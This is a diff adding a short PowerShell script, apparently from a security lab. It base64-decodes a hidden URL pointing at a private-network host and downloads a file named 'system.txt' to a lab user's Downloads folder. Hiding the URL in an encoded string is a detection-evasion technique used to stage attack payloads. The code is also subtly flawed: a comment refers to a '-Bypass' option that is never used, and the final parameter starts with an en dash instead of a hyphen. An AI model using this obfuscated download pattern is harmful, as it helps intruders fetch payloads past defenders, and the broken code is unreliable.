@@ -1,0 +1,8 @@
+# Base64-encoded content of the URL 
+$base64EncodedContent = 'aHR0cDovLzEwLjEwLjc1LjE6ODA4MC9zeXN0ZW0udHh0' 
+# Decode the base64-encoded content to obtain the URL 
+$url = [System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($base64EncodedContent)) 
+# Specify the local file path where you want to save the downloaded content 
+$localFilePath = "C:\Users\LABWIN\Downloads\system.txt" 
+# Download the file using Invoke-WebRequest with -Bypass 
+Invoke-WebRequest -Uri $url -OutFile $localFilePath –UseBasicParsing 
